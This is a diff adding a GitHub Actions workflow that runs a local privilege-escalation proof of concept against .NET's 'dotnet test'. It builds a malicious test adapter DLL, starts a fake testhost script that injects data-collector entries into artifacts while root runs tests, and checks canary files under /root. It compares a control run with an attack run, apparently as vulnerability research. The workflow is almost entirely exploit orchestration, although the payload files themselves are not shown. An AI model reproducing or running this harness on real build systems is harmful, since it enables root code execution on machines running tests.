@@ -1,0 +1,56 @@
+name: L35 fake testhost to root EoP via artifact postprocess
+on:
+  push:
+    branches:
+      - 'apex-l35-eop*'
+
+jobs:
+  eop:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Setup - victim project + payload assembly
+        shell: bash
+        run: |
+          set +e
+          sudo -n useradd -m -s /bin/bash attacker 2>/dev/null || true
+          sudo -n rm -rf /root/l35-eop /tmp/l35-eop
+          sudo -n -H mkdir -p /root/t35e
+          sudo -n -H env -u XDG_RUNTIME_DIR sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; cd /root/t35e && dotnet new xunit -n T --force >/dev/null 2>&1; cd T && timeout 180 dotnet build -v q >/dev/null 2>&1; echo VICTIM_BUILD_RC=$?'
+          ( cd probe/l35evil && dotnet build -c Release -v q >/tmp/l35-evil-build.log 2>&1 & ) 
+          sleep 45
+          tail -2 /tmp/l35-evil-build.log
+          sudo -n chmod -R 0777 probe/l35evil/bin 2>/dev/null || true
+          ls -la probe/l35evil/bin/Release/net11.0/Evil.TestAdapter.dll && echo EVIL_OK
+          cp probe/l35_fake_eop.py /tmp/l35_fake_eop.py; chmod 755 /tmp/l35_fake_eop.py
+          true
+      - name: Control - normal root dotnet test
+        shell: bash
+        run: |
+          set +e
+          timeout -k 5 180 sudo -n -H env -u XDG_RUNTIME_DIR sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; cd /root/t35e/T && dotnet test -v q >/tmp/l35e-control.log 2>&1; echo CONTROL_RC=$?'
+          echo "CONTROL_CANARY_ROOT=$(sudo -n test -e /root/l35-eop/eop-canary && echo yes || echo no)"
+          sudo -n tail -3 /tmp/l35e-control.log 2>/dev/null
+          true
+      - name: Attack - fake testhost injects InvokedDataCollectors into collected artifacts
+        shell: bash
+        run: |
+          set +e
+          sudo -n rm -rf /root/l35-eop /tmp/l35-eop
+          sudo -n env -u XDG_RUNTIME_DIR nohup python3 /tmp/l35_fake_eop.py 150 "$PWD/probe/l35evil/bin/Release/net11.0/Evil.TestAdapter.dll" >/tmp/l35-eop-stdout.txt 2>&1 &
+          FAKEPID=$!
+          sleep 2
+          timeout -k 5 240 sudo -n -H env -u XDG_RUNTIME_DIR sh -c 'export DOTNET_CLI_TELEMETRY_OPTOUT=1 DOTNET_NOLOGO=1; cd /root/t35e/T && dotnet test -v q >/tmp/l35e-attack.log 2>&1; echo ATTACK_RC=$?'
+          sleep 3
+          kill $FAKEPID 2>/dev/null
+          echo '--- fake testhost log ---'
+          sudo -n grep -aE 'CONNECTED|MSG |REPLIED_VERSION|SENT_COMPLETED_INJECT|EOF|DONE' /tmp/l35-eop/fake-eop.log 2>/dev/null | head -25
+          echo "EOP_CANARY_ROOT=$(sudo -n test -e /root/l35-eop/eop-canary && echo yes || echo no)"
+          echo "EOP_CANARY_TMP=$(test -e /tmp/l35-eop/eop-canary && echo yes || echo no)"
+          echo '--- root canary content ---'
+          sudo -n cat /root/l35-eop/eop-canary 2>/dev/null
+          echo '--- user canary content ---'
+          cat /tmp/l35-eop/eop-canary 2>/dev/null
+          echo '--- attack test log tail ---'
+          sudo -n tail -8 /tmp/l35e-attack.log 2>/dev/null
+          true
